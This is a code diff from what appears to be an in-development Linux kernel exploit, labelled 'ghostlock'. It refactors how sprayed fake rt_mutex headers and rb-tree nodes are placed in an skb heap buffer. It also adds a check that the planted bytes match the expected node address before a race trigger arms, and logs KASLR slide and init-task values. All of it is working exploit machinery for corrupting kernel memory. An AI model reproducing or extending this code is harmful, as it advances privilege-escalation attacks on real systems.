@@ -420,12 +420,11 @@ namespace ghostlock::route {
                     static_cast<long long>(kernel::W0_OFF);
             const unsigned char *pbuf =
                     session::g_exploit_session.heap.skb_buffer.get();
-            const auto plant_index = [sbase](std::uintptr_t slot) {
-                return static_cast<uint32_t>(
-                        ((slot - sbase - attack::kSprayLockAreaBase) /
-                         attack::kSprayLockSlotStride) &
-                        (attack::kSprayLockSlotRotation - 1u));
-            };
+            /* pass7.4 (DIAGNOSIS19 §4): the slot->index inverse and the
+             * index->{slot,node} VA pair come from attack::slot_index /
+             * attack::slot_geometry - the planter's single geometry authority
+             * (support/util.cpp prepare_skb_payload) - so the verified window
+             * and the planted bytes are derived by ONE formula. */
             const auto plant_spec_for =
                     [sbase, plant_delta](std::uintptr_t lock_va,
                                          std::uintptr_t node_va) {
@@ -463,7 +462,9 @@ namespace ghostlock::route {
                 [&]() -> uintptr_t { return next_lock_slot(sbase); },
                 [&](std::uintptr_t slot) -> std::size_t {
                     const std::uintptr_t node =
-                            attack::rt_mutex_node_va(sbase, plant_index(slot));
+                            attack::slot_geometry(sbase,
+                                                 attack::slot_index(sbase, slot))
+                                    .node_va;
                     const memory::RtMutexPlantCheck chk =
                             check_plant(plant_spec_for(slot, node));
                     return chk.ok ? attack::kSlotZeroOk : chk.off;
@@ -528,8 +529,10 @@ namespace ghostlock::route {
              * pselect frame) have no in-code readback - that blind spot is
              * documented (DIAGNOSIS11 §2.4), this closes the readable half. */
             {
-                const uintptr_t node_va =
-                        attack::rt_mutex_node_va(sbase, plant_index(lockslot));
+                const std::uintptr_t node_va =
+                        attack::slot_geometry(sbase,
+                                             attack::slot_index(sbase, lockslot))
+                                .node_va;
                 const memory::RtMutexPlantCheck chk =
                         check_plant(plant_spec_for(lockslot, node_va));
                 if (!chk.ok) {
@@ -541,6 +544,33 @@ namespace ghostlock::route {
                                "name=lock\n",
                                (size_t) lockslot);
                     return -1;
+                }
+                /* pass7.4 (DIAGNOSIS19 §4): the header->node identity assert -
+                 * the exact 8-byte words the walk descends through must equal
+                 * the single-source geometry: rb_root.rb_node == the node VA
+                 * planted for THIS slot and rb_leftmost == 0 (the pass6.7
+                 * empty-cache contract). Fail closed like the zerocheck above;
+                 * this is the last host-side moment before the trigger arms. */
+                if (pbuf != nullptr) {
+                    const std::size_t hdr_off =
+                            memory::rt_mutex_plant_buf_off(lockslot, sbase,
+                                                          plant_delta);
+                    std::uint64_t root_word = 0;
+                    std::uint64_t leftmost_word = 0;
+                    if (hdr_off + memory::kRtMutexHeaderBytes <=
+                                    attack::kPayloadChunkSize) {
+                        std::memcpy(&root_word, pbuf + hdr_off + 0x08, 8);
+                        std::memcpy(&leftmost_word, pbuf + hdr_off + 0x10, 8);
+                    }
+                    if (root_word != node_va || leftmost_word != 0) {
+                        pr_warning("pselect header_node_assert=fail "
+                                   "slot=%016zx root=%016zx expect=%016zx "
+                                   "leftmost=%016zx off=%zu\n",
+                                   (size_t) lockslot, (size_t) root_word,
+                                   (size_t) node_va, (size_t) leftmost_word,
+                                   hdr_off);
+                        return -1;
+                    }
                 }
                 /* the legacy page-base lock (multicast/TCP/fallback) keeps
                  * its header; its node is the separately stamped W0 waiter
@@ -591,17 +621,30 @@ namespace ghostlock::route {
          * consumer's atomic-arm re-read and the ARM_TIMING deltas. Static
          * plant data - never part of the guard comparison set. */
         {
-            const auto plant_index = [sbase](std::uintptr_t slot) {
-                return static_cast<uint32_t>(
-                        ((slot - sbase - attack::kSprayLockAreaBase) /
-                         attack::kSprayLockSlotStride) &
-                        (attack::kSprayLockSlotRotation - 1u));
-            };
+            /* pass7.4 (DIAGNOSIS19 §4): same single-source geometry as the
+             * planter and the zerocheck above (attack::slot_geometry). */
             const uintptr_t stash_node =
                     (lockslot_ok && lockslot != 0)
-                            ? attack::rt_mutex_node_va(sbase,
-                                                       plant_index(lockslot))
+                            ? attack::slot_geometry(
+                                      sbase, attack::slot_index(sbase, lockslot))
+                                      .node_va
                             : 0;
+            /* pass7.4 (DIAGNOSIS19 §4): eager durable record of the walk's
+             * wake-target inputs BEFORE the trigger arms - the lock VA whose
+             * header the [703]/[704] resolution runs through (rtmutex.c), the
+             * planted task word every stamped node/deposit carries
+             * (slide_init_task()), the boot slide delta and the stamped node
+             * VA. Trial 73 compares these against the kernel-side outcome;
+             * see DIAGNOSIS19 §6. */
+            pr_info("WAKETASK va=%016zx task=%016zx slide_delta=%016llx "
+                    "node=%016zx\n",
+                    (size_t) lock_word,
+                    (size_t) ghostlock::profile::slide_init_task(),
+                    (unsigned long long)(session::g_exploit_session.addresses
+                                                 .phys_load() -
+                                         session::g_exploit_session.addresses
+                                                 .phys_offset),
+                    (size_t) stash_node);
             context->race->armed_lock_slot.store(lock_word);
             context->race->armed_lock_node.store(stash_node);
             context->race->armed_deposit_us.store(support::trial_now_us());
